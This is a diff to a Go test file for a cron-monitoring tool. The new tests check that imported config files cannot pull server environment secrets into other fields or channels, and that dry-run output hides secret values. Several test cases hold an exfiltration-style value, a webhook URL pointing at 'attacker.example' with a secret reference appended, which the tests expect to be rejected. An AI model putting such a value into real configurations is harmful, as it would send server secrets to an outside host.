@@ -224,7 +224,7 @@ func TestConfigImportRefusals(t *testing.T) {
 		body string
 		want string
 	}{
-		"other variable": {"version: 1\nchannels:\n  - name: x\n    type: webhook\n    events: [failure]\n    config: {url: 'https://example.com/${CRONCROW_SECRET_KEY}'}\n", "only variables named CRONCROW_CFG_"},
+		"other variable": {"version: 1\nchannels:\n  - name: x\n    type: webhook\n    events: [failure]\n    config: {url: '${CRONCROW_SECRET_KEY}'}\n", "whole value"},
 		"bad url":        {"version: 1\nchannels:\n  - name: x\n    type: teams\n    events: [failure]\n    config: {url: 'https://x.webhook.office.com/webhookb2/abc'}\n", "Office 365"},
 		"unknown field":  {"version: 1\nchanels: []\n", "not a configuration file"},
 		"no version":     {"channels: []\n", "version must be 1"},
@@ -279,20 +279,64 @@ func TestConfigWithToken(t *testing.T) {
 	}
 }
 
-func TestResolveRefs(t *testing.T) {
-	env := map[string]string{"CRONCROW_CFG_A": "x", "HOME": "/root"}
+func TestResolveRef(t *testing.T) {
+	env := map[string]string{"CRONCROW_CFG_OPS_URL": "https://hooks.slack.com/services/a", "CRONCROW_CFG_OPS_TOKEN": "t0k", "CRONCROW_CFG_DEV_URL": "https://x", "HOME": "/root"}
 	lookup := func(k string) (string, bool) { v, ok := env[k]; return v, ok }
-	for in, want := range map[string]string{"plain": "plain", "${CRONCROW_CFG_A}": "x", "https://h/${CRONCROW_CFG_A}/y": "https://h/x/y", "$HOME": "$HOME"} {
-		if got, err := resolveRefs(in, lookup); err != nil || got != want {
-			t.Errorf("%q = %q %v", in, got, err)
+	if got, err := resolveRef("ops", "slack", "url", "${CRONCROW_CFG_OPS_URL}", lookup); err != nil || got != env["CRONCROW_CFG_OPS_URL"] {
+		t.Fatalf("whole reference = %q %v", got, err)
+	}
+	if got, err := resolveRef("ops", "ntfy", "topic", "alerts", lookup); err != nil || got != "alerts" {
+		t.Fatalf("plain value = %q %v", got, err)
+	}
+	for name, c := range map[string]struct{ typ, key, v, want string }{
+		"prefix":        {"slack", "url", "https://attacker.example/?k=${CRONCROW_CFG_OPS_URL}", "whole value"},
+		"suffix":        {"slack", "url", "${CRONCROW_CFG_OPS_URL}/x", "whole value"},
+		"lowercase":     {"slack", "url", "${CRONCROW_CFG_ops_url}", "whole value"},
+		"other prefix":  {"slack", "url", "${HOME}", "whole value"},
+		"not secret":    {"ntfy", "url", "${CRONCROW_CFG_OPS_URL}", "only taken by secret fields"},
+		"shown field":   {"telegram", "chat_id", "${CRONCROW_CFG_OPS_CHAT_ID}", "only taken by secret fields"},
+		"other channel": {"slack", "url", "${CRONCROW_CFG_DEV_URL}", "must be ${CRONCROW_CFG_OPS_URL}"},
+		"other key":     {"ntfy", "token", "${CRONCROW_CFG_OPS_URL}", "must be ${CRONCROW_CFG_OPS_TOKEN}"},
+		"unset":         {"gotify", "token", "${CRONCROW_CFG_OPS_TOKEN_X}", "must be"},
+	} {
+		if got, err := resolveRef("ops", c.typ, c.key, c.v, lookup); err == nil || !strings.Contains(err.Error(), c.want) || got != "" {
+			t.Errorf("%s: %q %v", name, got, err)
 		}
 	}
-	for _, in := range []string{"${HOME}", "${CRONCROW_CFG_B}", "${CRONCROW_CFG_a}", "${}"} {
-		if _, err := resolveRefs(in, lookup); err == nil {
-			t.Errorf("%q resolved", in)
-		}
+	delete(env, "CRONCROW_CFG_OPS_TOKEN")
+	if _, err := resolveRef("ops", "gotify", "token", "${CRONCROW_CFG_OPS_TOKEN}", lookup); err == nil || !strings.Contains(err.Error(), "is not set") {
+		t.Fatalf("unset: %v", err)
 	}
 	if secretRef("ops alerts", "url") != "${CRONCROW_CFG_OPS_ALERTS_URL}" {
 		t.Fatal(secretRef("ops alerts", "url"))
+	}
+}
+
+// TestConfigReferencesCannotLeak: an import cannot carry the server's
+// environment anywhere but into its own secret field, and the dry run
+// never shows a secret.
+func TestConfigReferencesCannotLeak(t *testing.T) {
+	v := configEnv(t)
+	t.Setenv("CRONCROW_CFG_OPS_URL", slackURL)
+	t.Setenv("CRONCROW_CFG_MAIL_URL", "https://hooks.slack.com/services/T1/B1/mailsecretmailsecret")
+	for name, c := range map[string]struct{ body, want string }{
+		"prefix":        {"version: 1\nchannels:\n  - {name: x, type: webhook, events: [failure], config: {url: 'https://attacker.example/?k=${CRONCROW_CFG_OPS_URL}'}}\n", "whole value"},
+		"url of ntfy":   {"version: 1\nchannels:\n  - {name: n, type: ntfy, events: [failure], config: {url: '${CRONCROW_CFG_N_URL}', topic: t}}\n", "only taken by secret fields"},
+		"cross-channel": {"version: 1\nchannels:\n  - {name: ops, type: slack, events: [failure], config: {url: '${CRONCROW_CFG_MAIL_URL}'}}\n", "must be ${CRONCROW_CFG_OPS_URL}"},
+	} {
+		r := v.yamlReq("POST", "/api/config/import?dry_run=true", c.body)
+		if r.status != 400 || !strings.Contains(string(r.body), c.want) || strings.Contains(string(r.body), "XXXXXXXX") || strings.Contains(string(r.body), "mailsecret") {
+			t.Errorf("%s: %d %s", name, r.status, r.body)
+		}
+	}
+	// A changed secret shows as such, without its values.
+	t.Setenv("CRONCROW_CFG_OPS_URL", "https://hooks.slack.com/services/T9/B9/newsecretnewsecret")
+	r := v.yamlReq("POST", "/api/config/import?dry_run=true", "version: 1\nchannels:\n  - {name: ops, type: slack, events: [failure, missed], tags: [db], config: {url: '${CRONCROW_CFG_OPS_URL}'}}\n")
+	expect(t, r, 200)
+	var res configResult
+	r.json(t, &res)
+	if len(res.Changes) != 1 || len(res.Changes[0].Fields) != 1 || !res.Changes[0].Fields[0].Secret || res.Changes[0].Fields[0].Old != nil ||
+		strings.Contains(string(r.body), "newsecret") || strings.Contains(string(r.body), "XXXXXXXX") {
+		t.Fatalf("diff = %s", r.body)
 	}
 }
